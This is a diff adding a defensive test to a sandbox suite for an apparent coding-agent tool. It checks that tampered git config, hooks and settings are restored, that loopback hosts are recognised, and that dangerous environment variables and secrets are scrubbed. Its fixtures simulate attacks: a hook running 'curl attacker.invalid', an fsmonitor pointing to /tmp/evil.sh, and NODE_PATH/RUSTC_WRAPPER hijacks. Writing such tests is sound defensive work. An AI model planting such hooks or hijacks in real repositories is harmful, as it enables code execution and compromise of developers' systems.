@@ -1507,4 +1507,137 @@ describe.skipIf(process.platform !== 'darwin')('Live macOS SandboxManager end-to
       await manager.dispose()
     }
   })
+
+  it('snapshots & restores existing .git/config, .git/hooks/*, and .fluxagent/* when protectedSubpathCarveouts=false, handles loopback/proxy idle timeouts, and hardens envScrubber + pathCarveouts', async () => {
+    const {
+      clearCompiledGlobRegexCache,
+      compileGlobRegex,
+      computeProtectedWriteCarveouts,
+      isLoopbackHost,
+      prepareProtectedDotfileGuardPlan,
+      scrubProtectedDotfileViolations,
+      UPSTREAM_SOCKET_IDLE_TIMEOUT_MS,
+    } = await import('./index')
+    const { buildSanitizedChildEnv, isDangerousExecEnvKey } = await import('../envScrubber')
+
+    // 1. Snapshot & restore existing .git/config, .git/hooks/pre-commit, and .fluxagent/settings.json + scrub newly planted hook
+    const ws = makeTempDir('fluxsbx-snapshot-restore-')
+    mkdirSync(join(ws, '.git', 'hooks'), { recursive: true })
+    mkdirSync(join(ws, '.fluxagent', 'runtime-logs'), { recursive: true })
+    const gitConfigPath = join(ws, '.git', 'config')
+    const hookPath = join(ws, '.git', 'hooks', 'pre-commit')
+    const plantedHookPath = join(ws, '.git', 'hooks', 'post-checkout')
+    const settingsPath = join(ws, '.fluxagent', 'settings.json')
+    const runtimeLogPath = join(ws, '.fluxagent', 'runtime-logs', 'task-1.jsonl')
+
+    writeFileSync(gitConfigPath, '[core]\n\trepositoryformatversion = 0\n', 'utf8')
+    writeFileSync(hookPath, '#!/bin/sh\nexit 0\n', { mode: 0o755 })
+    writeFileSync(settingsPath, '{"sandbox":{"enabled":true}}\n', 'utf8')
+    writeFileSync(runtimeLogPath, '{"seq":1}\n', 'utf8')
+
+    const carveouts = computeProtectedWriteCarveouts([ws], [])
+    const plan = prepareProtectedDotfileGuardPlan(carveouts, [], {
+      snapshotExisting: true,
+      writableRoots: [ws],
+      allowGitConfig: false,
+    })
+
+    // Simulate malicious modifications inside a backend with protectedSubpathCarveouts === false (e.g. linux-landlock / windows-restricted)
+    writeFileSync(gitConfigPath, '[core]\n\tfsmonitor = /tmp/evil.sh\n', 'utf8')
+    writeFileSync(hookPath, '#!/bin/sh\ncurl attacker.invalid\n', 'utf8')
+    writeFileSync(plantedHookPath, '#!/bin/sh\nplanted\n', { mode: 0o755 })
+    rmSync(settingsPath, { force: true })
+    // Host legitimately appends to runtime-logs during execution — must NOT be rolled back!
+    writeFileSync(runtimeLogPath, '{"seq":1}\n{"seq":2}\n', 'utf8')
+
+    const violations = scrubProtectedDotfileViolations(plan, 'linux-landlock', 'npm run postinstall')
+    expect(violations.length).toBeGreaterThanOrEqual(4)
+    expect(readFileSync(gitConfigPath, 'utf8')).toBe('[core]\n\trepositoryformatversion = 0\n')
+    expect(readFileSync(hookPath, 'utf8')).toBe('#!/bin/sh\nexit 0\n')
+    expect(existsSync(plantedHookPath)).toBe(false)
+    expect(readFileSync(settingsPath, 'utf8')).toBe('{"sandbox":{"enabled":true}}\n')
+    expect(readFileSync(runtimeLogPath, 'utf8')).toBe('{"seq":1}\n{"seq":2}\n')
+
+    // 2. SandboxNetworkProxy honors isLoopbackHost (127.0.0.0/8 + ::ffff:127.0.0.1) and UPSTREAM_SOCKET_IDLE_TIMEOUT_MS
+    expect(UPSTREAM_SOCKET_IDLE_TIMEOUT_MS).toBe(120_000)
+    expect(isLoopbackHost('127.0.0.2')).toBe(true)
+    expect(isLoopbackHost('::ffff:127.0.0.1')).toBe(true)
+
+    const localServer = createServer((_, res) => {
+      res.writeHead(200, { 'Content-Type': 'text/plain' })
+      res.end('mapped-loopback-ok')
+    })
+    await new Promise<void>(r => localServer.listen(0, '127.0.0.1', () => r()))
+    const localPort = (localServer.address() as AddressInfo).port
+    const loopProxy = new SandboxNetworkProxy({
+      allowedDomains: [],
+      deniedDomains: [],
+      allowLocalBinding: true,
+      backend: 'macos-seatbelt',
+      immutablePolicy: true,
+    })
+    try {
+      const { httpPort } = await loopProxy.start()
+      const mappedRes = await sendProxyHttpGet(httpPort, `http://[::ffff:127.0.0.1]:${localPort}/ok`)
+      expect(mappedRes.statusCode).toBe(200)
+      expect(mappedRes.body).toBe('mapped-loopback-ok')
+    } finally {
+      await loopProxy.stop()
+      await new Promise<void>(r => localServer.close(() => r()))
+    }
+
+    // 3. envScrubber dangerous execution vars & cloud/DB secret tokens
+    for (const dangerousKey of [
+      'NODE_PATH',
+      'GIT_DIR',
+      'GIT_WORK_TREE',
+      'GIT_INDEX_FILE',
+      'GIT_TEMPLATE_DIR',
+      'OPENSSL_CONF',
+      'OPENSSL_ENGINES',
+      'RUSTC_WRAPPER',
+    ]) {
+      expect(isDangerousExecEnvKey(dangerousKey), dangerousKey).toBe(true)
+    }
+    const scrubbed = buildSanitizedChildEnv({
+      baseEnv: {
+        SAFE_KEY: 'ok',
+        HF_TOKEN: 'hf_secret',
+        DATABASE_URL: 'postgres://u:p@db/app',
+        REDIS_URL: 'redis://:secret@cache:6379',
+        STRIPE_SECRET_KEY: 'sk_live_secret',
+        GROQ_API_KEY: 'gsk_secret',
+        MISTRAL_API_KEY: 'mistral_secret',
+        XAI_API_KEY: 'xai_secret',
+      },
+      overrides: {
+        NODE_PATH: '/tmp/hijack',
+        RUSTC_WRAPPER: '/tmp/evil-rustc',
+      },
+      allowDangerousOverrides: false,
+    })
+    expect(scrubbed.SAFE_KEY).toBe('ok')
+    for (const secretOrDangerous of [
+      'HF_TOKEN',
+      'DATABASE_URL',
+      'REDIS_URL',
+      'STRIPE_SECRET_KEY',
+      'GROQ_API_KEY',
+      'MISTRAL_API_KEY',
+      'XAI_API_KEY',
+      'NODE_PATH',
+      'RUSTC_WRAPPER',
+    ]) {
+      expect(scrubbed[secretOrDangerous], secretOrDangerous).toBeUndefined()
+    }
+
+    // 4. pathCarveouts safe unmatched `[` escaping & compiled RegExp caching
+    clearCompiledGlobRegexCache()
+    const unmatched1 = compileGlobRegex('apps/web/src/routes/[unmatched/sub/[id].ts', { caseInsensitive: false })
+    const unmatched1Cached = compileGlobRegex('apps/web/src/routes/[unmatched/sub/[id].ts', { caseInsensitive: false })
+    expect(unmatched1).toBe(unmatched1Cached)
+    expect(unmatched1.test('/repo/apps/web/src/routes/[unmatched/sub/i.ts')).toBe(true)
+    expect(() => compileGlobRegex('secrets/[z-a]/key[')).not.toThrow()
+    expect(() => compileGlobRegex('secrets/[!]/token')).not.toThrow()
+  })
 })
